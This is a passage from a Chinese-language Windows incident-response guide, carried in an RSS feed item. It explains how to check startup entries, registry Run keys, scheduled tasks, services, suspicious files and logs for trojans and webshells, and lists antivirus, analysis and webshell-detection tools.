+<p>程序在该目录下。 b、单击开始菜单 &gt;【运行】，输入 msconﬁg，查看是否存在命名异常的启动项目，是则取消勾选命名异常的启动项目，并到命令中显示的路径删除文件。 c、单击【开始】&gt;【运行】，输入 regedit，打开注册 表 ， 查 看 开 机 启 动 项 是 否 正 常 ， 特 别 注 意 如 下 三 个 注 册 表 项 ： HKEY_CURRENT_USER\software\micorsoft\windows\currentversion\run</p>
+<p>HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run</p>
+<p>HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Runonce 检查右侧是否有启动异常的项目，如有请删除，并建议安装杀毒软件进行病毒查杀，清除残留病毒或木马。</p>
+<p>d、利用安全软件查看启动项、开机时间管理等。</p>
+<p>e、组策略，运行gpedit.msc。</p>
+<p>2、检查计划任务</p>
+<p>检查方法：</p>
+<p>a、单击【开始】&gt;【设置】&gt;【控制面板】&gt;【任务计划】，查看计划任务属性，便可以发现木马文件的路径。</p>
+<p>b、单击【开始】&gt;【运行】；输入 cmd，然后输入at，检查计算机与网络上的其它计算机之间的会话或计划任务，如有，则确认是否为正常连接。</p>
+<p>3、服务自启动</p>
+<p>检查方法：单击【开始】&gt;【运行】，输入services.msc，注意服务状态和启动类型，检查是否有异常服务。</p>
+<h4 id="14-检查系统相关信息">1.4 检查系统相关信息</h4><p>1、查看系统版本以及补丁信息</p>
+<p>检查方法：单击【开始】&gt;【运行】，输入systeminfo，查看系统信息</p>
+<p>2、查找可疑目录及文件检查方法：</p>
+<p>a、 查看用户目录，新建账号会在这个目录生成一个用户目录，查看是否有新建用户目录。</p>
+<p>Window 2003 C:\Documents and Settings Window 2008R2 C:\Users\</p>
+<p>b、单击【开始】&gt;【运行】，输入%UserProﬁle%\Recent，分析最近打开分析可疑文件。</p>
+<p>c、在服务器各个目录，可根据文件夹内文件列表时间进行排序，查找可疑文件。</p>
+<p>d、回收站、浏览器下载目录、浏览器历史记录</p>
+<p>e、修改时间在创建时间之前的为可疑文件                              3、得到发现WEBSHELL、远控木马的创建时间，如何找出同一时间范围内创建的文件？</p>
+<p>a、利用 Registry Workshop 注册表编辑器的搜索功能，可以找到最后写入时间区间的文件。</p>
+<p>b、利用计算机自带文件搜索功能，指定修改时间进行搜索。</p>
+<h4 id="15-自动化查杀">1.5 自动化查杀</h4><p>病毒查杀</p>
+<p>检查方法：下载安全软件，更新最新病毒库，进行全盘扫描。</p>
+<p>webshell查杀</p>
+<p>检查方法：选择具体站点路径进行webshell查杀，建议使用两款webshell查杀工具同时查杀，可相互补充规则库的不足。</p>
+<h4 id="16-日志分析">1.6 日志分析</h4><p>系统日志</p>
+<p>分析方法：</p>
+<p>a、前提：开启审核策略，若日后系统出现故障、安全事故则可以查看系统的日志文件，排除故障，追查入侵者的信息等。</p>
+<p>b、Win+R打开运行，输入“eventvwr.msc”，回车运行，打开“事件查看器”。C、导出应用程序日志、安全日志、系统日志，利用Log Parser进行分析。</p>
+<p>WEB访问日志</p>
+<p>分析方法：</p>
+<p>a、找到中间件的web日志，打包到本地方便进行分析。                            b、推荐工具：Window下，推荐用 EmEditor 进行日志分析，支持大文本，搜索效率还不错。</p>
+<p>Linux下，使用Shell命令组合查询分析</p>
+<h3 id="0x02-工具篇">0x02 工具篇</h3><p><strong>2.1</strong> <strong>病毒分析</strong>PCHunter：<a href="http://www.xuetr.com/"target="_blank" rel="noopener noreferrer">http://www.xuetr.com </a>火绒剑：<a href="https://www.huorong.cn/"target="_blank" rel="noopener noreferrer">https://www.huorong.cn</a></p>
+<p>Process Explorer：https://docs.microsoft.com/zh-cn/sysinternals/downloads/process-explorer processhacker：https://processhacker.sourceforge.io/downloads.php autoruns：https://docs.microsoft.com/en-us/sysinternals/downloads/autoruns OTL：https://www.bleepingcomputer.com/download/otl/ SysInspector：http://download.eset.com.cn/download/detail/?product=sysinspector</p>
+<h4 id="22-病毒查杀">2.2 病毒查杀</h4><p>卡巴斯基：<a href="http://devbuilds.kaspersky-labs.com/devbuilds/KVRT/latest/full/KVRT.exe"target="_blank" rel="noopener noreferrer">http://devbuilds.kaspersky-labs.com/devbuilds/KVRT/latest/full/KVRT.exe </a>（推荐理由：绿色版、最新病毒库）</p>
+<p>大蜘蛛：<a href="http://free.drweb.ru/download%2Bcureit%2Bfree"target="_blank" rel="noopener noreferrer">http://free.drweb.ru/download+cureit+free</a>（推荐理由：扫描快、一次下载只能用1周，更新病毒库） 火绒安全软件：<a href="https://www.huorong.cn/"target="_blank" rel="noopener noreferrer">https://www.huorong.cn</a>                                                          360杀毒：http://sd.360.cn/download_center.html</p>
+<h4 id="23-病毒动态">2.3 病毒动态</h4><p>CVERC-国家计算机病毒应急处理中心：<a href="http://www.cverc.org.cn/"target="_blank" rel="noopener noreferrer">http://www.cverc.org.cn</a></p>
+<p>微步在线威胁情报社区：<a href="https://x.threatbook.cn/"target="_blank" rel="noopener noreferrer">https://x.threatbook.cn</a></p>
+<p>火绒安全论坛：<a href="http://bbs.huorong.cn/forum-59-1.html"target="_blank" rel="noopener noreferrer">http://bbs.huorong.cn/forum-59-1.html </a>爱毒霸社区：<a href="http://bbs.duba.net/"target="_blank" rel="noopener noreferrer">http://bbs.duba.net</a></p>
+<p>腾讯电脑管家：http://bbs.guanjia.qq.com/forum-2-1.html</p>
+<h4 id="24-在线病毒扫描网站">2.4 在线病毒扫描网站</h4><p><a href="http://www.virscan.org/"target="_blank" rel="noopener noreferrer">http://www.virscan.org </a>//多引擎在线病毒扫描网 v1.02，当前支持 41 款杀毒引擎</p>
+<p><a href="https://habo.qq.com/"target="_blank" rel="noopener noreferrer">https://habo.qq.com </a>//腾讯哈勃分析系统<a href="https://virusscan.jotti.org/"target="_blank" rel="noopener noreferrer">https://virusscan.jotti.org </a>//Jotti恶意软件扫描系统</p>
+<p><a href="http://www.scanvir.com/"target="_blank" rel="noopener noreferrer">http://www.scanvir.com </a>//针对计算机病毒、手机病毒、可疑文件等进行检测分析</p>
+<h4 id="25-webshell查杀">2.5 webshell查杀</h4><p>D盾_Web查杀：http://www.d99net.net/index.asp</p>
+<p>河马webshell查杀：<a href="http://www.shellpub.com/"target="_blank" rel="noopener noreferrer">http://www.shellpub.com</a></p>
+<p>深信服Webshell网站后门检测工具：http://edr.sangfor.com.cn/backdoor_detection.html Safe3：http://www.uusec.com/webshell.zip</p>
+]]></content:encoded>
+    </item>
+  </channel>
+</rss>
